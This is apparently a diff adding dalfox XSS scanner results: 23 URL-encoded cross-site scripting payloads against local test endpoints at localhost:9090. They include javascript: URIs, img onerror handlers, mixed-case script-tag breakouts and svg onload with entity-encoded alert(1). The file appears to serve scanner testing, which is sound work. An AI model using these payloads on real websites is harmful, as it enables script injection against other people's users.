@@ -1,0 +1,27 @@
+: 
+original: 164
+: 23
+==================================================
+ #1: http://localhost:9090/xss/dom/domwrite?in=%3Balert%281%29%3B
+ #2: http://localhost:9090/xss/dom/domwrite?in=javascript%3Aalert%281%29
+ #3: http://localhost:9090/xss/dom/domwrite?in=%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%601%60%3E
+ #4: http://localhost:9090/xss/dom/domwrite?in=javascript%3Aalert%281%29
+ #5: http://localhost:9090/xss/dom/domwrite?in=%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%601%60%3E
+ #6: http://localhost:9090/xss/dom/domwrite?in=%3Balert%281%29%3B
+ #7: http://localhost:9090/xss/dom/domwrite?in=javascript%3Aalert%281%29
+ #8: http://localhost:9090/xss/dom/domwrite?in=%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%601%60%3E
+ #9: http://localhost:9090/xss/dom/domwrite?in=%3Balert%281%29%3B
+ #10: http://localhost:9090/xss/dom/domwrite?in=javascript%3Aalert%281%29
+ #11: http://localhost:9090/xss/dom/domwrite?in=%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%601%60%3E
+ #12: http://localhost:9090/xss/dom/domwrite?in=%3Balert%281%29%3B
+ #13: http://localhost:9090/xss/reflect/full1?in=change_me%27%3Easd
+ #14: http://localhost:9090/xss/reflect/full1?in=change_me%22%3E%3Ca+href%3D%22javascript%26colon%3Balert%281%29%22%3Eclick
+ #15: http://localhost:9090/xss/reflect/full1?in=change_me%3C%2FScriPt%3E%3CsCripT+class%3Ddalfox%3Ealert%281%29%3C%2FsCriPt%3E
+ #16: http://localhost:9090/xss/reflect/enc2?in=enc2%27%3Easd
+ #17: http://localhost:9090/xss/reflect/enc2?in=enc2%22%3Easd
+ #18: http://localhost:9090/xss/reflect/onmouseover_div_unquoted?in=changeme6%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+ #19: http://localhost:9090/xss/reflect/onmouseover?in=changeme4%27%22%3E%3Csvg%2Fonload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+ #20: http://localhost:9090/xss/reflect/onmouseover?in=changeme4%27%3Easd
+ #21: http://localhost:9090/xss/reflect/onmouseover?in=changeme4%22%3Easd
+ #22: http://localhost:9090/xss/reflect/onmouseover?in=changeme4%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+ #23: http://localhost:9090/xss/reflect/basic?in=2change%27%3E%3Csvg%2Fclass%3D%27dalfox%27onLoad%3Dalert%281%29%3E
